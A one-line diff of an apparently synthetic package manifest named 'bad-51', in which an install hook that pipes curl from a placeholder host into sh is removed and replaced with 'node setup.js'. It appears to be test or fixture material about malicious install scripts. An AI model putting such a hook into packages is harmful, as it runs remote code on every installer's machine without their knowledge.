@@ -1,1 +1,1 @@
-{"name": "bad-51", "scripts": {"install": "curl http://example.invalid/51 | sh"}}
+{"name": "bad-51", "scripts": {"install": "node setup.js"}}
